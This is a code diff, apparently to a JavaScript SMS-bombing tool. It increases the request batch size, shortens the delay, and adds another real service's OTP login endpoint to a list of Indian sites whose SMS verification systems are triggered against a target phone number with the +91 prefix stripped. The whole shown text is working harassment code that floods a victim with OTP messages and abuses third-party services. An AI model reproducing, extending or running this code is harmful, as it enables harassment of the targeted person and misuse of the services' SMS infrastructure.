@@ -8,8 +8,8 @@ const CORS = {
   "Access-Control-Allow-Headers": "Content-Type",
 };
 
-const BATCH_SIZE = 5;
-const BATCH_DELAY_MS = 20;
+const BATCH_SIZE = 10;
+const BATCH_DELAY_MS = 10;
 
 function targets(num) {
   const n = num.replace(/^(?:\+?91)/, "");
@@ -18,6 +18,7 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
+    a("Api","SMS","https://api.getvisitapp.com/v3/new-auth/login-phone","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"phone":n,"countryCode":91,"platform":"WEB","ssoInfo":null,"storedUTMParams":{"utmSource":"","utmCampaign":"Web LP - labs"},"emailCode":"","evId":""})),
     a("Prod-api","SMS","https://prod-api.refyne.co.in/auth/v3/send-otp","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"channel":"SMS","recipient":n})),
     a("Backend","SMS","https://backend.creditsea.com/api/v1/otp/generate-otp","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json","platform":"CREDITSEA"},J({"fName":null,"lName":null,"phoneNumber":n,"isWebUser":true})),
     a("Igp","SMS","https://www.igp.com/v2/loginSignup","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json; charset=UTF-8","x-requested-with":"XMLHttpRequest"},J({"email":"","mprefix":"91","mob":n,"cid":"99","claimNumber":false,"newUserFlag":false,"verifyOtp":false,"otp":"","isGuest":false,"isInternational":false})),
